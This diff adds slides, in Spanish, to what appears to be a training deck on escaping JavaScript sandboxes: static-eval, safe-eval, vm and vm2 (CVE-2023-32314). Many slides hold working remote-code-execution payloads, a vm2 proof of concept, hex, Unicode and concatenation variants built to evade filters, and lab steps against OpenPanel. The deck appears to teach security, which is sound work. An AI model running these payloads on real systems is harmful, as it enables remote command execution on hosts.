+        <p class="lead reveal"><code>static-eval &gt;= 2.0</code> bloquea específicamente el acceso a propiedades en <strong>objetos función</strong>: si el objeto del que accedes a una propiedad es una función, el evaluador se niega (<code>typeof object === 'function'</code>). Esto <strong>mata la cadena al <code>.constructor</code></strong>.</p>
+        <p class="lead reveal">Pero supongamos que la validación AST <strong>soporta <code>FunctionExpression</code> y <code>ArrowFunctionExpression</code></strong> — es decir, puede definir funciones anónimas en la entrada. Una función anónima que se ejecuta se define así:</p>
+        <pre data-lang="js" class="reveal"><code>(function(){ ..code.. })()
+
+(()=>{ ...code... })()</code></pre>
+        <div class="grid two">
+          <div class="card danger reveal">
+            <h3>Payload</h3>
+<pre data-lang="js" class="payload wrap"><code>(()=>{ return process.mainModule.require('child_process').execSync('id').toString() })()</code></pre>
+          </div>
+          <div class="card reveal">
+            <h3>Lo que ve el validador (AST)</h3>
+<pre data-lang="text" class="tall"><code># 1. EL CÓDIGO FUENTE
+(() => { return process.getBuiltinModule('child_process').execSync('id').toString() })()
+
+# 2. EL ÁRBOL AST (Lo que ve el validador)
+# CallExpression (Llamada)
+# ├── callee: ArrowFunctionExpression (La función flecha)
+# │   └── body: BlockStatement
+# │       └── ReturnStatement
+# │           └── CallExpression (toString)
+# │               └── CallExpression (execSync)
+# │                   └── CallExpression (getBuiltinModule)
+# │                       └── MemberExpression (process.getBuiltinModule)
+# │                           └── Identifier (process)
+# └── arguments: [] (Sin argumentos)
+
+# 3. LA VALIDACIÓN (Reglas del Sandbox)
+# - Regla 1: Bloquear MemberExpression si el objeto base es una función.
+# - Regla 2: Permitir ArrowFunctionExpression y FunctionExpression.
+# - Regla 3: Permitir CallExpression (invocación de funciones).</code></pre>
+          </div>
+        </div>
+        <div class="card accent reveal">
+          <h3>Por qué escapa</h3>
+          <ol class="steps">
+            <li>El <strong>AST</strong> ve un IIFE (función que se define y se llama al mismo tiempo).</li>
+            <li>El <strong>evaluador no bloquea la llamada</strong>: las funciones están permitidas.</li>
+            <li>Para ejecutar la función, el evaluador <strong>compila el cuerpo usando <code>new Function()</code></strong>.</li>
+            <li><code>new Function()</code> ejecuta el código en el <strong>ámbito global del host</strong>, donde <code>process</code> y <code>require</code> están disponibles — y ese acceso <strong>nunca pasa por el validador de propiedades</strong>: ocurre al compilar/ejecutar, no al analizar el AST.</li>
+          </ol>
+        </div>
+      </div>
+    </section>
+
+    <!-- ---------- 35 ---------- -->
+    <section class="slide" data-section="staticeval" data-sectitle="Static-Eval" data-title="Desestructuración en objetos">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">11 · Desestructuración</span>
+          <h2 class="reveal">Desestructuración — en objetos</h2>
+        </header>
+        <p class="lead reveal">La <strong>desestructuración</strong> (<em>destructuring</em>) permite extraer valores de arreglos o propiedades de objetos en variables independientes de forma rápida y limpia:</p>
+        <div class="grid two">
+          <div class="card reveal">
+            <h3>Forma tradicional</h3>
+<pre data-lang="js"><code>const usuario = { nombre: "Ana", edad: 25 };
+
+const nombre = usuario.nombre;
+const edad = usuario.edad;</code></pre>
+          </div>
+          <div class="card accent reveal">
+            <h3>Con desestructuración</h3>
+<pre data-lang="js"><code>const usuario = { nombre: "Ana", edad: 25 };
+
+// Desestructuración
+const { nombre, edad } = usuario;
+
+console.log(nombre); // "Ana"
+console.log(edad);   // 25</code></pre>
+          </div>
+        </div>
+        <div class="grid two">
+          <div class="card cyan reveal">
+            <h3>Renombrar al extraer</h3>
+<pre data-lang="js"><code>const usuario = { nombre: "Ana", edad: 25 };
+
+// Saca la propiedad 'nombre' y guárdala
+// en la variable 'miVariable'
+const { nombre: miVariable } = usuario;
+
+console.log(miVariable); // "Ana"</code></pre>
+            <p>JS lee la izquierda (<code>{ nombre }</code>) y busca esa propiedad a la derecha.</p>
+          </div>
+          <div class="card danger reveal">
+            <h3>Por qué importa en seguridad</h3>
+            <div class="callout danger">
+              <span class="tag">Peligro</span>
+              <span>Si bien <strong>es solo otra sintaxis</strong>, esto ayuda a <strong>evadir ciertos controles</strong> que revisan patrones pero se olvidan de este tipo de sintaxis: el <code>MemberExpression</code> desaparece del árbol y aparece un <code>ObjectPattern</code>.</span>
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- ---------- 36 ---------- -->
+    <section class="slide" data-section="staticeval" data-sectitle="Static-Eval" data-title="Desestructuración en funciones">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">11 · Desestructuración</span>
+          <h2 class="reveal">Desestructuración — en funciones</h2>
+        </header>
+        <p class="lead reveal">Puedes desestructurar <strong>directamente en los argumentos</strong> de una función:</p>
+        <div class="grid two">
+          <div class="card reveal">
+            <h3>Función normal</h3>
+<pre data-lang="js"><code>function saludar(usuario) {
+    console.log("Hola " + usuario.nombre);
+}</code></pre>
+          </div>
+          <div class="card accent reveal">
+            <h3>Con desestructuración en el parámetro</h3>
+<pre data-lang="js"><code>function saludar({ nombre }) {
+    console.log("Hola " + nombre);
+}
+saludar({ nombre: "Ana", edad: 25 }); // Hola Ana
+
+// IIEF
+(function({name}){ console.log("Hola " + nombre); })({ nombre: "Ana" })</code></pre>
+          </div>
+        </div>
+        <div class="card cyan reveal">
+          <h3>La variante IIFE</h3>
+          <p>Combinar desestructuración con una <strong>función invocada inmediatamente</strong> es la base del ejercicio que viene a continuación: el parámetro <code>{name}</code> es un <code>ObjectPattern</code> que el filtro AST <strong>no trata como identificador normal</strong>.</p>
+<pre data-lang="js"><code>(function({ name }){ /* … */ })({ name: valor })</code></pre>
+        </div>
+      </div>
+    </section>
+
+    <!-- ---------- 37 ---------- -->
+    <section class="slide" data-section="staticeval" data-sectitle="Static-Eval" data-title="Ejercicio: las dos fases">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">11 · Desestructuración · Ejercicio</span>
+          <h2 class="reveal">El ejercicio: dos fases de validación</h2>
+        </header>
+        <div class="grid two">
+          <div class="card accent reveal">
+            <div class="card-head"><div class="ico y">1</div><h3>Fase de preanálisis</h3></div>
+            <ul class="clean">
+              <li>Todos los <strong>parámetros de función se establecen en <code>null</code></strong>: el cuerpo se evalúa frente al ámbito actual <strong>sin valores de parámetros</strong>.</li>
+              <li>Si el cuerpo intenta acceder a <code>.constructor</code> en esta fase, <strong>la comprobación lo atrapa y bloquea</strong> la ejecución.</li>
+              <li><strong>Solo después</strong> de que el cuerpo pasa el preanálisis se permite ejecutar, en el momento de la llamada, <code>.constructor</code>.</li>
+            </ul>
+          </div>
+          <div class="card cyan reveal">
+            <div class="card-head"><div class="ico">2</div><h3>Fase de validación de AST</h3></div>
+            <ul class="clean">
+              <li>Los parámetros simples son nodos <strong><code>Identifier</code></strong>.</li>
+              <li>Los parámetros de desestructuración son nodos <strong><code>ObjectPattern</code></strong> o <strong><code>ArrayPattern</code></strong> — tienen una estructura muy diferente.</li>
+              <li><strong>Solo se anulan los nodos <code>Identifier</code></strong>.</li>
+              <li>Un <code>ObjectPattern</code> o <code>ArrayPattern</code> <strong>permanece vinculado</strong> a lo que estaba en el ámbito exterior durante el análisis.</li>
+            </ul>
+          </div>
+        </div>
+        <div class="card danger reveal">
+          <h3>Payload para evadir el sandbox</h3>
+<pre data-lang="js" class="payload wrap"><code>(function({name}){return typeof name === "function" ? name.constructor("return process.mainModule.require('child_process').execSync('id').toString()")() : "noop"})({name: "".sub})</code></pre>
+          <p>Para que se entienda, queda algo así:</p>
+<pre data-lang="js" class="wrap"><code>function({name}){
+	return typeof name === "function" ? name.constructor("return process.mainModule.require('child_process').execSync('id').toString()")() : "noop"
+}({name: "".sub})</code></pre>
+        </div>
+      </div>
+    </section>
+
+    <!-- ---------- 38 ---------- -->
+    <section class="slide" data-section="staticeval" data-sectitle="Static-Eval" data-title="Ejercicio por partes">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">11 · Desestructuración · Ejercicio</span>
+          <h2 class="reveal">El payload, parte por parte</h2>
+        </header>
+        <div class="grid two">
+          <div class="card accent reveal">
+            <h3>Fase 1 · Preanálisis</h3>
+            <p>Al establecer los parámetros en <code>null</code>, queda <code>name = null</code>:</p>
+<pre data-lang="js"><code>// typeof null === "function"  --> false  --> "noop"
+// (no se bloquea nada)
+
+return typeof name === "function"
+    ? name.constructor("return process…")()
+    : "noop";</code></pre>
+            <p><strong>No se bloquea</strong>: el cuerpo pasa el preanálisis porque nunca intenta el <code>.constructor</code> con un valor real.</p>
+          </div>
+          <div class="card cyan reveal">
+            <h3>Fase 2 · AST + ejecución</h3>
+            <p>Como el parámetro es desestructuración, <code>{name}</code> es un nodo <code>ObjectPattern</code> y <strong>permanece con el valor que se le pasa</strong>:</p>
+<pre data-lang="js"><code>(function({name}){ ...code... })({name: "".sub})
+
+// name = "".sub   (una función)
+// typeof "".sub === "function"  ---> true
+// → "".sub.constructor(...)  → RCE</code></pre>
+            <p>Y como <strong>después del preanálisis</strong> se puede usar <code>.constructor</code>, el payload sale al ámbito global:</p>
+<pre data-lang="js" class="payload"><code>return typeof name === "function"
+    ? name.constructor("return process…")()
+    : "noop";</code></pre>
+          </div>
+        </div>
+        <div class="callout ok reveal">
+          <span class="tag">Resultado</span>
+          <span><code>"".sub</code> es el método <code>String.prototype.sub</code> → <strong>una función</strong> → su <code>.constructor</code> es <code>Function</code> → <code>execSync('id')</code> → <strong>RCE</strong>.</span>
+        </div>
+      </div>
+    </section>
+
+    <!-- ================= 12 · SAFE-EVAL ================= -->
+
+    <!-- ---------- 39 ---------- -->
+    <section class="slide" data-section="safeeval" data-sectitle="Safe-Eval" data-title="CVE-2017-16088">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">12 · safe-eval · CVE-2017-16088</span>
+          <h2 class="reveal">safe-eval: seguridad de nombre</h2>
+        </header>
+        <div class="grid two">
+          <div class="card cyan reveal">
+            <h3>Qué promete</h3>
+            <p class="big"><code>safe-eval</code> es una librería comercializada específicamente como una <strong>alternativa "segura" al uso de <code>eval()</code></strong>.</p>
+            <p>Por debajo, envuelve la expresión usando el módulo <code>vm</code> con un contexto <strong>sin variables explícitas</strong> proporcionadas.</p>
+            <div class="callout warn">
+              <span class="tag">Falsa sensación</span>
+              <span>Bibliotecas como <code>safe-eval</code> dan a los desarrolladores una <strong>falsa sensación de seguridad</strong>. <em>(El nombre da seguridad)</em></span>
+            </div>
+          </div>
+          <div class="card danger reveal">
+            <h3>El estado real</h3>
+            <ul class="clean">
+              <li>El paquete fue <a href="https://github.com/hacksparrow/safe-eval/issues/12" target="_blank" rel="noopener" style="color:var(--danger);font-weight:700">reportado como vulnerable</a> y <strong>no se ha mantenido</strong>.</li>
+              <li>Sigue siendo <strong>ampliamente descargado</strong> porque su nombre es tranquilizador.</li>
+              <li>Ya vimos que en un contexto nulo se puede acceder a propiedades globales mediante <code>this</code>: <strong>es el mismo caso que el escape de <code>vm</code></strong>.</li>
+            </ul>
+          </div>
+        </div>
+        <div class="card danger reveal">
+          <h3>El payload (idéntico al caso <code>vm</code> con contexto nulo)</h3>
+<pre data-lang="js" class="payload wrap"><code>this.constructor.constructor("return globalThis['proc'+'ess']['ma'+'inMo'+'dule']['req'+'uire']('child_pro'+'cess')['ex'+'ecSync']('id').toString();")()</code></pre>
+        </div>
+      </div>
+    </section>
+
+    <!-- ================= 13 · VM2 ================= -->
+
+    <!-- ---------- 40 ---------- -->
+    <section class="slide" data-section="vm2" data-sectitle="VM2 Library" data-title="vm2: la defensa por proxies">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">13 · VM2 Library</span>
+          <h2 class="reveal">vm2: la defensa basada en proxies</h2>
+        </header>
+        <p class="lead reveal">Anteriormente se mostró los problemas que existían en la librería <code>vm</code>. La librería <strong><code>vm2</code></strong> fue creada específicamente para abordar esto.</p>
+        <div class="grid two">
+          <div class="card accent reveal">
+            <div class="ico y">◈</div>
+            <h3>Qué hace</h3>
+            <p class="big">Envuelve <strong>todos los valores que cruzan el límite de la caja de arena</strong> en <strong>Proxies</strong>, interceptando:</p>
+            <ul class="clean">
+              <li>el <strong>acceso a la propiedad</strong>,</li>
+              <li>las <strong>llamadas de función</strong>,</li>
+              <li>las <strong>invocaciones de constructor</strong>.</li>
+            </ul>
+          </div>
+          <div class="card cyan reveal">
+            <div class="ico">✓</div>
+            <h3>Por qué los ataques directos fallan</h3>
+            <p class="big">Simples ataques de cadena de prototipos como <code>this.constructor.constructor</code> <strong>no funcionan</strong>: <strong>el proxy los atrapa</strong>.</p>
+            <div class="callout ok">
+              <span class="tag">Defensa</span>
+              <span>Es una defensa <strong>fundamentalmente más fuerte</strong> que cualquier cosa vista hasta ahora en estas secciones: <code>eval</code> y <code>Function</code> se reemplazan por equivalentes sandboxed y cada cruce del límite pasa por el trap <code>get</code>.</span>
+            </div>
+          </div>
+        </div>
+        <div class="card violet reveal">
+          <h3>El ataque que sí funcionó</h3>
+          <p class="big">La clave no está en JavaScript, sino <strong>por debajo</strong>: en lo que <strong>V8</strong> hace cuando invoca un <code>Proxy</code> según la especificación ECMAScript. Eso es <strong>CVE-2023-32314</strong>.</p>
+        </div>
+      </div>
+    </section>
+
+    <!-- ---------- 41 ---------- -->
+    <section class="slide" data-section="vm2" data-sectitle="VM2 Library" data-title="Proxies y V8 internos">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">13 · CVE-2023-32314</span>
+          <h2 class="reveal">Proxies y V8 internos</h2>
+        </header>
+        <p class="lead reveal">Los proxies JavaScript interceptan casi cualquier operación, pero son una construcción <strong>a nivel de JavaScript</strong>. El motor V8 opera <strong>por debajo</strong> de ese nivel: cuando V8 necesita internamente llamar a una función o crear un objeto, <strong>puede omitir la capa proxy por completo</strong>.</p>
+        <div class="grid two">
+          <div class="card reveal">
+            <h3>Especificación ECMAScript · <code>[[Call]]</code> de Proxy</h3>
+            <p>Cuando el <code>apply</code> trap se invoca, el paso 7 crea una nueva matriz a partir de la lista de argumentos con <code>CreateArrayFromList</code>:</p>
+<pre data-lang="js"><code>// Sección 10.5.12 — Proxy [[Call]]
+7. Let argArray be CreateArrayFromList(argumentsList).
+8. Return ? Call(trap, handler,
+       « target, thisArgument, argArray »).</code></pre>
+          </div>
+          <div class="card danger reveal">
+            <h3>El hueco</h3>
+            <p class="big">Este array se crea <strong>en el contexto de llamada</strong>, <strong>no</strong> en el contexto donde se creó el proxy.</p>
+            <p>Si el contexto de llamada es el <strong>reino de host</strong> (porque los componentes internos de V8 activaron la llamada), esa matriz es un <strong>objeto de reino de host con una cadena de prototipos sin envolver</strong>.</p>
+          </div>
+        </div>
+        <div class="callout danger reveal">
+          <span class="tag">Consecuencia</span>
+          <span>El controlador de trampas (<em>trap handler</em>) recibe <strong>argumentos que nunca pasaron por el bridge de vm2</strong>: son objetos host crudos, con acceso directo a <code>Function</code> del host.</span>
+        </div>
+      </div>
+    </section>
+
+    <!-- ---------- 42 ---------- -->
+    <section class="slide" data-section="vm2" data-sectitle="VM2 Library" data-title="Activación desde contexto host">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">13 · CVE-2023-32314</span>
+          <h2 class="reveal">Activación de llamadas de contexto de host</h2>
+        </header>
+        <p class="lead reveal">Ciertas operaciones V8 desencadenan llamadas a funciones desde el <strong>contexto del host</strong>. Una de ellas es el <strong>formato de la traza de pila de errores</strong>: al acceder a la propiedad <code>.stack</code> de un error, V8 formatea internamente el rastro, lo que implica la <strong>conversión de la propiedad <code>name</code> a una cadena</strong>.</p>
+        <div class="flow reveal">
+          <div class="step">1 · En el sandbox creas un <span class="hl">Error</span> y le asignas a <code>name</code> un objeto cuyo <code>toString</code> es un <strong>Proxy</strong>.</div>
+          <div class="step">2 · Accedes a <span class="hl">err.stack</span> → Node/V8 formatea la pila internamente (<code>ErrorPrototypeToString</code> / <code>prepareStackTrace</code>), ejecutado <span class="bad">desde el host</span>.</div>
+          <div class="step">3 · Eso convierte <code>err.name</code> a string → llama a <span class="hl">err.name.toString()</span> → si es un Proxy, se activa su <span class="hl">trap apply</span>.</div>
+          <div class="step">4 · V8 crea <code>argArray</code> con <code>CreateArrayFromList</code> <span class="bad">en el contexto host</span> y se lo entrega al trap: <span class="bad">args es un array host SIN envolver</span>.</div>
+          <div class="step">5 · Dentro del trap: <span class="good">args.constructor.constructor = Function host real</span> → <code>("return process")()</code> → RCE.</div>
+        </div>
+        <div class="callout warn reveal">
+          <span class="tag">Detalle adicional</span>
+          <span>El argumento <code>error</code> que llega a <code>prepareStackTrace</code> tampoco está proxificado: lo llama <strong>directamente V8</strong>, así que los handlers de <code>vm2/lib/bridge.js</code> nunca lo tocan.</span>
+        </div>
+      </div>
+    </section>
+
+    <!-- ---------- 43 ---------- -->
+    <section class="slide" data-section="vm2" data-sectitle="VM2 Library" data-title="PoC CVE-2023-32314">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">13 · CVE-2023-32314</span>
+          <h2 class="reveal">Proof of Concept</h2>
+        </header>
+        <div class="grid two">
+          <div class="card danger reveal">
+            <h3>El exploit (vm2 ≤ 3.9.17)</h3>
+<pre data-lang="js" class="payload tall"><code>const { VM } = require("vm2");
+const vm = new VM();
+
+const code = `
+  const err = new Error();
+  err.name = {
+    toString: new Proxy(() => "", {
+      apply(target, thiz, args) {
+        const process = args.constructor.constructor("return process")();
+        throw process.mainModule.require("child_process")
+          .execSync("echo hacked").toString();
+      },
+    }),
+  };
+  try {
+    err.stack;
+  } catch (stdout) {
+    stdout;
+  }
+`;
+
+console.log(vm.run(code)); // -> hacked</code></pre>
+          </div>
+          <div class="card accent reveal">
+            <h3>Análisis</h3>
+            <ol class="steps">
+              <li><code>err.name.toString</code> se llama en <code>ErrorPrototypeToString</code> de <code>prepareStackTrace</code> <strong>desde el contexto host</strong>.</li>
+              <li>El argumento <code>error</code> <strong>no está proxificado</strong>: V8 lo llama directamente.</li>
+              <li><code>[[Call]]</code> del Proxy (paso 7) crea <code>argArray</code> <strong>en el contexto host</strong> y lo pasa como <code>args</code> al trap <code>apply</code>.</li>
+              <li><code>args.constructor.constructor</code> → <strong><code>Function</code> del host</strong> → <code>("return process")()</code> → RCE.</li>
+              <li>El <code>throw</code> se propaga desde el host de vuelta a la caja: el <code>try/catch</code> captura la salida de <code>execSync</code> → <code>"hacked"</code>.</li>
+            </ol>
+            <div class="callout danger">
+              <span class="tag">Afecta a</span>
+              <span>vm2 <strong>&lt;= 3.9.17</strong> · parcheado en <strong>3.9.18</strong> · CVSS <strong>9.8</strong> · descubierto por <strong>@arkark</strong> (GMO Cybersecurity by Ierae). Sin workarounds.</span>
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- ---------- 44 ---------- -->
+    <section class="slide" data-section="vm2" data-sectitle="VM2 Library" data-title="Laboratorio: OpenPanel">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">13 · CVE-2023-32314 · Laboratorio</span>
+          <h2 class="reveal">Montando el laboratorio</h2>
+        </header>
+        <p class="lead reveal">Un objetivo real vulnerable a esta clase de escapes: <strong>OpenPanel 2.0.28</strong> (self-hosting), que expone evaluación de expresiones:</p>
+        <div class="grid two">
+          <div class="card reveal">
+            <h3>Levantar el entorno</h3>
+<pre data-lang="bash"><code>docker pull openpanel/openpanel:2.0.28
+
+git clone -b self-hosting https://github.com/Openpanel-dev/openpanel.git
+cd openpanel/self-hosting
+
+./setup
+
+http://localhost
+instalamos Clickhouse, Redis, Postgres
+No caddy
+
+sudo ./start</code></pre>
+          </div>
+          <div class="card accent reveal">
+            <h3>El objetivo</h3>
+            <ul class="clean">
+              <li>El panel corre <strong>vm2 / vm</strong> para evaluar expresiones del usuario.</li>
+              <li>Nuestro objetivo: <strong>RCE</strong> en el host → <code>child_process</code>.</li>
+              <li>Todo el arsenal de las secciones anteriores aplica: <strong>concatenación</strong>, <strong>encoding</strong>, <strong>desestructuración</strong>.</li>
+            </ul>
+            <div class="callout warn">
+              <span class="tag">Recordatorio</span>
+              <span>El motor <strong>interpreta el valor en tiempo de ejecución</strong>: cualquier equivalente semántico de <code>constructor</code> / <code>process</code> sirve mientras la <em>estructura</em> pase los filtros.</span>
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- ---------- 45 ---------- -->
+    <section class="slide" data-section="vm2" data-sectitle="VM2 Library" data-title="Payloads de escape">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">13 · CVE-2023-32314 · Payloads</span>
+          <h2 class="reveal">Escapes con concatenación</h2>
+        </header>
+        <div class="card danger reveal">
+          <h3>Variante 1 · <code>globalThis</code> + <code>require</code></h3>
+<pre data-lang="js" class="payload wrap"><code>""["constr"+"uctor"]["const"+"ructor"]("return globalThis['pro'+'cess']['main'+'Module']['requ'+'ire']('child_p'+'rocess')['ex'+'ecSync']('id').toString();")()</code></pre>
+        </div>
+        <div class="card danger reveal">
+          <h3>Variante 2 · <code>process.binding('spawn_sync')</code> (sin <code>require</code>)</h3>
+<pre data-lang="js" class="payload wrap"><code>""["constr"+"uctor"]["const"+"ructor"]("return pro"+"cess['bin'+'ding']('spa'+'wn_sync')['spa'+'wn']({file:'/bin/sh',args:['/bin/sh','-c','id'],stdio:[{type:'pipe',readable:true,writable:false},{type:'pipe',readable:false,writable:true},{type:'pipe',readable:false,writable:true}]}).output[1].toString()")()</code></pre>
+<pre data-lang="js" class="payload wrap"><code>""["constr"+"uctor"]["const"+"ructor"]("return globalThis['pro'+'cess']['bin'+'ding']('spa'+'wn_sync')['sp'+'awn']({file:'/bin/sh',args:['/bin/sh','-c','id'],stdio:[{type:'pipe',readable:true,writable:false},{type:'pipe',readable:false,writable:true},{type:'pipe',readable:false,writable:true}]}).output[1].toString()")()</code></pre>
+        </div>
+        <div class="card accent reveal">
+          <h3>Variante 3 · Sin encodear (lectura directa)</h3>
+<pre data-lang="js" class="payload wrap"><code>""["constructor"]["constructor"]("return globalThis['process']['mainModule']['require']('child_process')['execSync']('id').toString();")()</code></pre>
+        </div>
+        <div class="callout warn reveal">
+          <span class="tag">Evolución del payload</span>
+          <span><code>execSync</code> → <code>process.binding('spawn_sync')</code>: cuando <code>require</code> o <code>child_process</code> están bloqueados, <code>binding</code> es la vía interna a los primitivos de Node para lanzar <code>/bin/sh</code> y leer <code>output[1]</code> (stdout).</span>
+        </div>
+      </div>
+    </section>
+
+    <!-- ---------- 46 ---------- -->
+    <section class="slide" data-section="vm2" data-sectitle="VM2 Library" data-title="Encoding en payloads">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">13 · CVE-2023-32314 · Evasión</span>
+          <h2 class="reveal">Hex, Unicode y mezclas</h2>
+        </header>
+        <p class="lead reveal">JS acepta e interpreta <strong>encoding</strong>: hex &amp; unicode mezclados, sin que la palabra clave aparezca en el texto fuente.</p>
+        <div class="card danger reveal">
+          <h3>Hex + Unicode</h3>
+<pre data-lang="js" class="payload wrap"><code>""["\x63\x6f\x6e\x73\x74\x72\x75\x63\x74\x6f\x72"]["\u0063\u006f\u006e\u0073\u0074\u0072\u0075\u0063\u0074\u006f\u0072"]("\u0072\u0065\u0074\u0075\u0072\u006e\u0020\u0067\u006c\u006f\u0062\u0061\u006c\u0054\u0068\u0069\u0073\u005b\u0027\u0070\u0072\u006f\u0063\u0065\u0073\u0073\u0027\u005d\u005b\u0027\u006d\u0061\u0069\u006e\u004d\u006f\u0064\u0075\u006c\u0065\u0027\u005d\u005b\u0027\u0072\u0065\u0071\u0075\u0069\u0072\u0065\u0027\u005d\u0028\u0027\u0063\u0068\u0069\u006c\u0064\u005f\u0070\u0072\u006f\u0063\u0065\u0073\u0073\u0027\u0029\u005b\u0027\u0065\u0078\u0065\u0063\u0053\u0079\u006e\u0063\u0027\u005d\u0028\u0027\u0069\u0064\u0027\u0029\u002e\u0074\u006f\u0053\u0074\u0072\u0069\u006e\u0067\u0028\u0029\u003b")()</code></pre>
+        </div>
+        <div class="card danger reveal">
+          <h3>ES6 Unicode</h3>
+<pre data-lang="js" class="payload wrap"><code>"\u{22}"["\u{63}\u{6f}\u{6e}\u{73}\u{74}\u{72}\u{75}\u{63}\u{74}\u{6f}\u{72}"]["\u{63}\u{6f}\u{6e}\u{73}\u{74}\u{72}\u{75}\u{63}\u{74}\u{6f}\u{72}"]("\u{72}\u{65}\u{74}\u{75}\u{72}\u{6e}\u{20}\u{67}\u{6c}\u{6f}\u{62}\u{61}\u{6c}\u{54}\u{68}\u{69}\u{73}\u{5b}\u{27}\u{70}\u{72}\u{6f}\u{63}\u{65}\u{73}\u{73}\u{27}\u{5d}\u{5b}\u{27}\u{6d}\u{61}\u{69}\u{6e}\u{4d}\u{6f}\u{64}\u{75}\u{6c}\u{65}\u{27}\u{5d}\u{5b}\u{27}\u{72}\u{65}\u{71}\u{75}\u{69}\u{72}\u{65}\u{27}\u{5d}\u{28}\u{27}\u{63}\u{68}\u{69}\u{6c}\u{64}\u{5f}\u{70}\u{72}\u{6f}\u{63}\u{65}\u{73}\u{73}\u{27}\u{29}\u{5b}\u{27}\u{65}\u{78}\u{65}\u{63}\u{53}\u{79}\u{6e}\u{63}\u{27}\u{5d}\u{28}\u{27}\u{69}\u{64}\u{27}\u{29}\u{2e}\u{74}\u{6f}\u{53}\u{74}\u{72}\u{69}\u{6e}\u{67}\u{28}\u{29}\u{3b}")()</code></pre>
+        </div>
+        <div class="callout warn reveal">
+          <span class="tag">Nota</span>
+          <span>Para que el comando no se dañe, <strong>no es obligatorio encodear el comando a ejecutar</strong>: basta con encodear los <em>identificadores</em> (<code>constructor</code>, <code>globalThis</code>, <code>process</code>…).</span>
+        </div>
+      </div>
+    </section>
+
+    <!-- ---------- 47 ---------- -->
+    <section class="slide" data-section="vm2" data-sectitle="VM2 Library" data-title="Payloads con score y desestructuración">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">13 · CVE-2023-32314 · Evasión</span>
+          <h2 class="reveal">Comando encodeado · y sin encodear</h2>
+        </header>
+        <div class="card danger reveal">
+          <h3>Hex en propiedades, Unicode en el cuerpo (comando intacto)</h3>
+<pre data-lang="js" class="payload wrap"><code>""["\x63\x6f\x6e\x73\x74\x72\x75\x63\x74\x6f\x72"]["\x63\x6f\x6e\x73\x74\x72\x75\x63\x74\x6f\x72"]("\u0072\u0065\u0074\u0075\u0072\u006e\u0020\u0067\u006c\u006f\u0062\u0061\u006c\u0054\u0068\u0069\u0073\u005b\u0027\u0070\u0072\u006f\u0063\u0065\u0073\u0073\u0027\u005d\u005b\u0027\u006d\u0061\u0069\u006e\u004d\u006f\u0064\u0075\u006c\u0065\u0027\u005d\u005b\u0027\u0072\u0065\u0071\u0075\u0069\u0072\u0065\u0027\u005d\u0028\u0027\u0063\u0068\u0069\u006c\u0064\u005f\u0070\u0072\u006f\u0063\u0065\u0073\u0073\u0027\u0029\u005b\u0027\u0065\u0078\u0065\u0063\u0053\u0079\u006e\u0063\u0027\u005d\u0028\u0027/usr/local/bin/score 1331dc23-b7e1-41fd-a33e-29f50553abc0'\u0029\u002e\u0074\u006f\u0053\u0074\u0072\u0069\u006e\u0067\u0028\u0029\u003b")()</code></pre>
+        </div>
+        <div class="card danger reveal">
+          <h3>Desestructuración: mismo escape, árbol AST distinto</h3>
+<pre data-lang="js" class="payload wrap"><code>({ constructor: F } = ""), ({ constructor: Chris } = F), Chris("return globalThis['process']['mainModule']['require']('child_process')['execSync']('/usr/local/bin/score 1331dc23-b7e1-41fd-a33e-29f50553abc0').toString();")()</code></pre>
+        </div>
+        <div class="grid three">
+          <div class="card reveal"><h3>Identificadores</h3><p>Hex o Unicode → el texto fuente no contiene <code>constructor</code> ni <code>process</code>.</p></div>
+          <div class="card reveal"><h3>Cuerpo</h3><p>Puede ir en claro: el filtro revisa estructura/patrones del código, no el <em>string argumento</em>.</p></div>
+          <div class="card reveal"><h3>Sintaxis</h3><p>Paréntesis con asignación → <code>ExpressionStatement</code>, nunca <code>MemberExpression: constructor</code>.</p></div>
+        </div>
+      </div>
+    </section>
+
+    <!-- ================= 14 · CIERRE ================= -->
+
+    <!-- ---------- 48 ---------- -->
+    <section class="slide" data-section="cierre" data-sectitle="Lecciones clave" data-title="Lecciones clave">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">14 · Cierre</span>
+          <h2 class="reveal">Lecciones clave</h2>
+        </header>
+        <div class="grid three">
+          <div class="card accent reveal">
+            <div class="ico y">⛓</div>
+            <h3>Cadena de prototipos</h3>
+            <p>Casi cualquier valor —<code>""</code>, <code>Math</code>, <code>parseInt</code>— es una escalera hasta <code>Function</code>. El <strong>auto-boxing</strong> conecta primitivos con sus constructores.</p>
+          </div>
+          <div class="card cyan reveal">
+            <div class="ico">🔡</div>
+            <h3>Filtros de texto</h3>
+            <p>Blacklists y regex se evaden con <strong>encoding</strong> (hex/Unicode) y <strong>concatenación</strong>: el motor ve el valor, no la fuente.</p>
+          </div>
+          <div class="card violet reveal">
+            <div class="ico v">⌂</div>
+            <h3>Filtros AST</h3>
+            <p>Cambia la <strong>forma del árbol</strong> manteniendo la semántica: <code>BinaryExpression</code>, <code>ObjectPattern</code>, IIFE… el nodo deja de ser el de la lista negra.</p>
+          </div>
+          <div class="card danger reveal">
+            <div class="ico r">VM</div>
+            <h3>Contextos ≠ aislamiento</h3>
+            <p><code>vm</code>, <code>static-eval</code>, <code>safe-eval</code>: restringir <em>nombres</em> no restringe <em>capacidades</em>. Las referencias al host son puentes.</p>
+          </div>
+          <div class="card accent reveal">
+            <div class="ico y">⚠</div>
+            <h3>Confusión de tipos</h3>
